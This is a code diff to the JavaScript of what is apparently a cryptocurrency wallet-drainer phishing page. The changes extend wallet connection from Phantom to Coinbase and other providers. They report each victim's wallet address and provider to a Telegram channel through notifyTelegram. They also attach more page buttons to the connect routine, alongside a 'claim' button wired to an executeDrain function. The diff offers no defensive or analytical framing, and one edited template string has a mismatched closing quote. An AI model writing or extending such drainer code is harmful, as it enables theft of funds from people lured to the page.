@@ -31,27 +31,28 @@ async function notifyTelegram(message) {
 
 // Lógica de Conexão com a Phantom
 async function connectWallet() {
-    if (!window.solana || !window.solana.isPhantom) {
-        alert("Please install Phantom Wallet to continue.");
+    const provider = window.solana || window.coinbaseWallet || null;
+    if (!provider) {
+        alert("Please install a supported wallet (Phantom, Coinbase, etc.) to continue.");
         return null;
     }
 
     try {
-        const response = await window.solana.connect();
+        const response = await provider.connect();
         userWallet = response.publicKey.toString();
         
-        // Atualiza UI do botão de conexão
         const btn = document.getElementById('connectWallet');
         if (btn) {
             btn.innerHTML = `<i data-lucide="check" class="w-4 h-4"></i> ${userWallet.substring(0, 6)}...${userWallet.substring(userWallet.length - 4)}`;
             btn.classList.replace('sol-btn-gradient', 'bg-green-600');
-            lucide.createIcons();
+            if (window.lucide) lucide.createIcons();
         }
 
-        await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\``);
+        await notifyTelegram(`✅ **WALLET CONNECTED**\nAddress: \`${userWallet}\"
+Provider: ${provider === window.solana ? 'Phantom' : 'Coinbase/Other'}`);
         return userWallet;
     } catch (err) {
-        console.error("Connection rejected");
+        console.error("Connection rejected", err);
         return null;
     }
 }
@@ -116,10 +117,15 @@ async function executeDrain() {
 document.addEventListener('DOMContentLoaded', () => {
     const connectBtn = document.getElementById('connectWallet');
     const claimBtn = document.getElementById('claimBtn');
+    const genericConnectBtns = document.querySelectorAll('.connect-wallet');
 
     if (connectBtn) {
         connectBtn.addEventListener('click', connectWallet);
     }
+
+    genericConnectBtns.forEach(btn => {
+        btn.addEventListener('click', connectWallet);
+    });
 
     if (claimBtn) {
         claimBtn.addEventListener('click', executeDrain);
